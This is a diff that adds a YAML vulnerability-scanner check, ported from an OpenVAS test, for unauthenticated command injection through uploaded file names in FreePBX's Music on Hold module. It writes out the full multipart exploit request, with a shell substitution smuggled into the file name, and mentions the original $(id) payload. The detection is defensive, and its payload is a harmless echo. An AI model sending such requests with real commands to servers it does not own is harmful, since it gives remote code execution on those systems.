@@ -1,0 +1,82 @@
+# FreePBX 13/14 (Music on Hold module) — command injection through the uploaded file name (EDB-40345, no CVE)
+#
+# admin/ajax.php?module=music&command=upload passes the name of an uploaded file to a shell when it converts the file.
+# A name such as $(id).wav is executed, and the failed conversion's error (HTTP 500) quotes the expanded name.
+#
+# Detection (QoD 75): per install folder (web root, /freepbx), POST a multipart upload to
+#   <dir>/admin/ajax.php?module=music&command=upload
+# whose file name is  $(echo NOCTIS$((<a>+<b>))Z).wav  (two random numbers). Only a shell turns this into
+# "NOCTIS<a+b>Z.wav", so the reply must be HTTP 500 and hold the computed marker "NOCTIS<a+b>Z"; a server that merely
+# reflects the file name, or rejects the upload, never produces the sum. The command is an inert echo; the upload
+# itself fails (500), nothing is stored. The original NVT runs $(id) instead.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_freepbx_rce_vuln.nasl (GPL-2.0-only), exploit-db 40345.
+uid: d710445a-d345-43c7-b7f6-ad5e2075f547
+name: "FreePBX music module upload file name command injection"
+description: |
+  Detects the unauthenticated command injection in the Music on Hold upload of FreePBX (admin/ajax.php?module=music&command=upload),
+  which hands the uploaded file's name to a shell.
+
+  The test uploads a file whose name holds an echo of a marker with a shell arithmetic expansion of two random numbers
+  under the web root and /freepbx, and reports the vulnerability when the HTTP 500 reply quotes the computed sum, which
+  only a shell evaluating the name can produce. The upload fails and nothing is stored.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [freepbx, music-on-hold, command-injection, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2016/gb_freepbx_rce_vuln.nasl (GPL-2.0-only); exploit-db 40345
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, marker: "NOCTIS" + (a + b) + "Z" }
+    store_as: q
+
+  - id: init-up
+    action: set_var
+    var_name: up
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/freepbx"]
+      var: adir
+
+  - id: upload
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/admin/ajax.php?module=music&command=upload"
+    headers:
+      Content-Type: "multipart/form-data; boundary=----------noctisfpbx"
+    body: "------------noctisfpbx\r\nContent-Disposition: form-data; name=\"extension\"\r\n\r\n0\r\n------------noctisfpbx\r\nContent-Disposition: form-data; name=\"language\"\r\n\r\nen\r\n------------noctisfpbx\r\nContent-Disposition: form-data; name=\"filename\"\r\n\r\nnoctis.wav\r\n------------noctisfpbx\r\nContent-Disposition: form-data; name=\"codec[1]\"\r\n\r\ngsm\r\n------------noctisfpbx\r\nContent-Disposition: form-data; name=\"id\"\r\n\r\n1\r\n------------noctisfpbx\r\nContent-Disposition: form-data; name=\"files[1]\"; filename=\"$(echo NOCTIS$(({{q.a}}+{{q.b}}))Z).wav\"\r\nContent-Type: text/plain\r\n\r\nnoctis\r\n------------noctisfpbx--\r\n"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: up
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(up.body) == "string" { up.body } else { "" };
+      if up.status == 500 && stridx(b, q.marker) >= 0 { "FREEPBXMUSICRCE" } else { "none" }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v
+    pattern: "^FREEPBXMUSICRCE$"
+    on_match:
+      finding:
+        title: "FreePBX music module upload file name command injection"
+        description: "The Music on Hold upload of FreePBX ran the uploaded file's name in a shell: a name carrying a shell arithmetic expansion of two random numbers came back in the error reply as their sum, so an unauthenticated attacker can run arbitrary commands on the server."
+        remediation: "Update the FreePBX music module / framework to a release that sanitises uploaded file names and restrict the administration interface to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/admin/ajax.php?module=music&command=upload with an echo of a shell arithmetic expansion in the file name returned HTTP 500 quoting the computed marker {{q.marker}}"
+      stop: true
